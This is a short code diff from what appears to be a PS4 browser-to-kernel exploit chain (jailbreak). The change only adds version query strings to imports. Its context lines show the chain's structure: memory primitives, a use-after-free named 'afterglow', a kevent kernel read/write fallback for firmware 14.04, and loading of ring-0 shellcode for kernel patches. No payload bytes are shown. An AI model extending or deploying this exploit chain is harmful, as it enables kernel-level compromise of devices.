@@ -1,7 +1,7 @@
-import { establishPrimitive } from "./core.js";
-import { installWindowP, pairStatus } from "./mem.js";
-import { int64 } from "./int64.js";
-import { offsetsFor, PS4 } from "./ps4_offsets.js";
+import { establishPrimitive } from "./core.js?v=3";
+import { installWindowP, pairStatus } from "./mem.js?v=3";
+import { int64 } from "./int64.js?v=3";
+import { offsetsFor, PS4 } from "./ps4_offsets.js?v=3";
 
 const outEl = document.getElementById("out");
 const stateEl = document.getElementById("state");
@@ -979,7 +979,7 @@ let mainMf = null,
       let ag = null;
       let agCtx = null;
       try {
-        ag = await import("./afterglow.js");
+        ag = await import("./afterglow.js?v=3");
         // Exactly what afterglow reaches for, counted rather than guessed.
         agCtx = {
           p: p, callAddr: callAddr, bufAddr: bufAddr, errno: errno,
@@ -1010,8 +1010,8 @@ let mainMf = null,
       if (!agOk && fwKey === "14.04" && params.get("afterglow") !== "probe") {
         mark("HX", "afterglow UAF failed on 14.04, trying sp_hx_krw kevent path");
         try {
-          const hxBridgeMod = await import("./hx_kevent.js");
-          const hxKrw = await import("./sp_hx_krw.js");
+          const hxBridgeMod = await import("./hx_kevent.js?v=3");
+          const hxKrw = await import("./sp_hx_krw.js?v=3");
 
           /* The kevent path needs a kernel base to seed stage3.
              Try to recover it from afterglow's STATE (the leak may
@@ -1457,7 +1457,7 @@ let mainMf = null,
                   /* Use PKB shellcode from sp_hx_tables to do all patches
                      in one ring-0 burst — same as the bootstrap in afterglow */
                   try {
-                    const tables = await import("./sp_hx_tables.js");
+                    const tables = await import("./sp_hx_tables.js?v=3");
                     const pkbHex = tables.HX1400_TABLES.PKB;
                     if (pkbHex) {
                       mark("HX", "loading PKB shellcode (" + (pkbHex.length / 2) + " bytes)");
